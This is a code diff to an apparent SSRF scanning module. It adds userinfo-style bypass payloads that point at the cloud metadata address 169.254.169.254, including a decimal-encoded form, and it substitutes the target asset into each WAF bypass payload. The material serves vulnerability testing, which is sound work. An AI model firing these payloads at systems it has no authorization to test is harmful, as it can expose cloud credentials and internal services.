@@ -487,6 +487,11 @@ class SsrfDepthChecks(_Base):
             "http://localhost:80/",
             "http://[::1]/",  # IPv6 localhost
         ],
+        "userinfo_allowlist": [
+            "http://{asset}@169.254.169.254/latest/meta-data/",
+            "http://{asset}@2852039166/latest/meta-data/",
+            "//{asset}@169.254.169.254/latest/meta-data/",
+        ],
     }
 
     async def run(self, ctx, client):
@@ -521,7 +526,9 @@ class SsrfDepthChecks(_Base):
         # 3. WAF bypass tests
         for technique, payloads in self.BYPASS_TECHNIQUES.items():
             for payload in payloads:
-                await self._test_payloads(ctx, client, params_to_test, payload, f"bypass-{technique}", evidence, findings, marker)
+                await self._test_payloads(ctx, client, params_to_test,
+                                          payload.replace("{asset}", ctx.asset),
+                                          f"bypass-{technique}", evidence, findings, marker)
 
         # 4. DNS rebinding / private IP tests
         private_ips = [
